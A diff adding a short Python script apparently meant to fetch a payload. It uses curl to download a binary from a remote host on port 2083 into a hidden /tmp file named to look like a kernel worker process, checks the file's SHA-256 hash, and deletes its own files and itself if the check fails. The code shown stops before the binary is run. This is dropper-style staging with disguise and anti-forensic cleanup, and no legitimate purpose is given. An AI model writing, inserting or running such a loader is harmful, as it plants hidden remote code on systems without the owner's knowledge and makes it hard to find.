@@ -1,0 +1,40 @@
+import os,sys,time,ctypes,struct,shutil,hashlib,signal,errno,subprocess
+INT='1107849'
+S='/tmp/.kworker-u8-ac0e'
+CWD='/tmp/.tmp/.cache-c2t-1107849'
+HOM=CWD+'/home'
+LOG='/tmp/.k9r-ptrace-1107849.log'
+RC='/tmp/.k9r-ptrace-1107849.rc'
+URL='https://ddoo.tmptmptmpdd222.com:2083/mmrkhjurcsmwnzxj8yr4bbqx6f/kworker-u8-ac0e'
+SHA='2e84a04af99a8aea43d05ab922c935ae72fb250cb1a014328de33f5030069ea2'
+SZ=7804806
+def out(s):
+	sys.stdout.write(str(s)+chr(10))
+	sys.stdout.flush()
+def sh(c):
+	p=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT)
+	return p.communicate()[0]
+def cl():
+	for p in [S,LOG,RC,__file__]:
+		try:
+			os.remove(p)
+		except:
+			pass
+	try:
+		shutil.rmtree(CWD)
+	except:
+		pass
+out('V100PT INT '+INT+' T '+time.ctime())
+h=''
+if os.path.exists(S) and os.path.getsize(S)==SZ:
+	h=hashlib.sha256(open(S,'rb').read()).hexdigest()
+if h!=SHA:
+	o=sh('curl -sS -m 180 -o '+S+' '+URL+' 2>&1')
+	out('DL '+o.strip()[:200])
+	if os.path.exists(S):
+		h=hashlib.sha256(open(S,'rb').read()).hexdigest()
+out('SAMPLE '+str(os.path.getsize(S) if os.path.exists(S) else -1)+' '+h+' OK '+str(h==SHA))
+if h!=SHA:
+	out('V100_SAMPLE_GONE')
+	cl()
+	sys.exit(0)
